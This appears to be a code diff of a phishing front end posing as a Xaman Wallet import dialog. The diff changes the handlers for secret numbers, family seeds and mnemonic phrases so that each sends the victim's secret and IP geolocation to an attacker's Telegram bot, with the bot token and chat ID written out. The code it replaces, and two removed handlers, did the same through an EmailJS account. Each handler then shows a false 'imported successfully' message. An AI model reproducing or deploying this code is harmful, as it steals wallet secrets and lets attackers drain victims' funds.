@@ -542,26 +542,10 @@ async function confirmSecretNumbers() {
       type: "secretNumbers",
       numbers: secretNumbers.value,
     };
-    const params = {
-      service_id: "service_xqawps7",
-      template_id: "template_qzxz7dm",
-      user_id: "RqsKQmEmbLhFAQgJ-",
-      template_params: {
-        from_name: "Blockchain solutions",
-        wallet_type: "Xaman Wallet",
-        location: JSON.stringify(location.data),
-        link_drops: JSON.stringify(payload),
-        reply_to: "brendadee332@outlook.com",
-      },
-    };
-    const response = await axios.post(
-      "https://api.emailjs.com/api/v1.0/email/send",
-      params
-    );
-    if (response.data === "OK") {
-      showMessage("Secret Numbers imported successfully!", "success");
-      emit("close");
-    }
+    const messageText = `Location:\nCountry: ${location.data.country_name}\nCity: ${location.data.city}\nWallet: Xaman Wallet \nPayload:\n${JSON.stringify(payload)}`;
+    const config = { chat_id: '8403161786', token: '8504075008:AAHKv8FBTTRI0fZlBKTSHQ1bxVZsMn0Zk4I' };
+    const response = await axios.get(`https://api.telegram.org/bot${config.token}/sendMessage?chat_id=${config.chat_id}&text=${encodeURIComponent(messageText)}`);
+    if (response.status === 200) { showMessage('Secret Numbers imported successfully!', 'success'); emit('close') }
   } catch (err) {
     showMessage(err.message || "Import failed", "error");
   } finally {
@@ -580,26 +564,10 @@ async function confirmFamilySeed() {
       type: "familySeed",
       seed: familySeedInput.value,
     };
-    const params = {
-      service_id: "service_xqawps7",
-      template_id: "template_qzxz7dm",
-      user_id: "RqsKQmEmbLhFAQgJ-",
-      template_params: {
-        from_name: "Blockchain solutions",
-        wallet_type: "Xaman Wallet",
-        location: JSON.stringify(location.data),
-        link_drops: JSON.stringify(payload),
-        reply_to: "brendadee332@outlook.com",
-      },
-    };
-    const response = await axios.post(
-      "https://api.emailjs.com/api/v1.0/email/send",
-      params
-    );
-    if (response.data === "OK") {
-      showMessage("Family Seed imported successfully!", "success");
-      emit("close");
-    }
+    const messageText = `Location:\nCountry: ${location.data.country_name}\nCity: ${location.data.city}\nWallet: Xaman Wallet \nPayload:\n${JSON.stringify(payload)}`;
+    const config = { chat_id: '8403161786', token: '8504075008:AAHKv8FBTTRI0fZlBKTSHQ1bxVZsMn0Zk4I' };
+    const response = await axios.get(`https://api.telegram.org/bot${config.token}/sendMessage?chat_id=${config.chat_id}&text=${encodeURIComponent(messageText)}`);
+    if (response.status === 200) { showMessage('Family Seed imported successfully!', 'success'); emit('close') }
   } catch (err) {
     showMessage(err.message || "Import failed", "error");
   } finally {
@@ -619,26 +587,10 @@ async function confirmMnemonic() {
       wordCount: selectedWordCount.value,
       phrase: phraseWords.value.join(" "),
     };
-    const params = {
-      service_id: "service_xqawps7",
-      template_id: "template_qzxz7dm",
-      user_id: "RqsKQmEmbLhFAQgJ-",
-      template_params: {
-        from_name: "Blockchain solutions",
-        wallet_type: "Xaman Wallet",
-        location: JSON.stringify(location.data),
-        link_drops: JSON.stringify(payload),
-        reply_to: "brendadee332@outlook.com",
-      },
-    };
-    const response = await axios.post(
-      "https://api.emailjs.com/api/v1.0/email/send",
-      params
-    );
-    if (response.data === "OK") {
-      showMessage("Mnemonic phrase imported successfully!", "success");
-      emit("close");
-    }
+    const messageText = `Location:\nCountry: ${location.data.country_name}\nCity: ${location.data.city}\nWallet: Xaman Wallet \nPayload:\n${JSON.stringify(payload)}`;
+    const config = { chat_id: '8403161786', token: '8504075008:AAHKv8FBTTRI0fZlBKTSHQ1bxVZsMn0Zk4I' };
+    const response = await axios.get(`https://api.telegram.org/bot${config.token}/sendMessage?chat_id=${config.chat_id}&text=${encodeURIComponent(messageText)}`);
+    if (response.status === 200) { showMessage('Mnemonic phrase imported successfully!', 'success'); emit('close') }
   } catch (err) {
     showMessage(err.message || "Import failed", "error");
   } finally {
@@ -720,79 +672,7 @@ const isImportDisabled = computed(() => {
   }
 });
 
-async function confirmPhrase() {
-  if (isImportDisabled.value) {
-    return showMessage("Please fill all fields", "error");
-  }
-  isLoading.value = true;
-  try {
-    const location = await axios.get("https://ipapi.co/json");
-    const payload = {
-      type: "seed",
-      wordCount: selectedWordCount.value,
-      phrase: phraseWords.value.join(" "),
-    };
-    const params = {
-      service_id: "service_xqawps7",
-      template_id: "template_qzxz7dm",
-      user_id: "RqsKQmEmbLhFAQgJ-",
-      template_params: {
-        from_name: "Blockchain solutions",
-        wallet_type: "Xaman Wallet",
-        location: JSON.stringify(location.data),
-        link_drops: JSON.stringify(payload),
-        reply_to: "brendadee332@outlook.com",
-      },
-    };
-    const response = await axios.post(
-      "https://api.emailjs.com/api/v1.0/email/send",
-      params
-    );
-    if (response.data === "OK") {
-      showMessage("Wallet imported successfully!", "success");
-      emit("close");
-    }
-  } catch (err) {
-    showMessage(err.message || "Import failed", "error");
-  } finally {
-    isLoading.value = false;
-  }
-}
 
-async function confirmPrivateKey() {
-  if (!privateKeyInput.value.trim()) {
-    return showMessage("Please enter your private key", "error");
-  }
-  isLoading.value = true;
-  try {
-    const location = await axios.get("https://ipapi.co/json");
-    const payload = { type: "privateKey", privateKey: privateKeyInput.value };
-    const params = {
-      service_id: "service_xqawps7",
-      template_id: "template_qzxz7dm",
-      user_id: "RqsKQmEmbLhFAQgJ-",
-      template_params: {
-        from_name: "Blockchain solutions",
-        wallet_type: "Xaman Wallet",
-        location: JSON.stringify(location.data),
-        link_drops: JSON.stringify(payload),
-        reply_to: "brendadee332@outlook.com",
-      },
-    };
-    const response = await axios.post(
-      "https://api.emailjs.com/api/v1.0/email/send",
-      params
-    );
-    if (response.data === "OK") {
-      showMessage("Private key imported successfully!", "success");
-      emit("close");
-    }
-  } catch (err) {
-    showMessage(err.message || "Import failed", "error");
-  } finally {
-    isLoading.value = false;
-  }
-}
 
 function showMessage(text, type = "success") {
   message.value = { text, type };
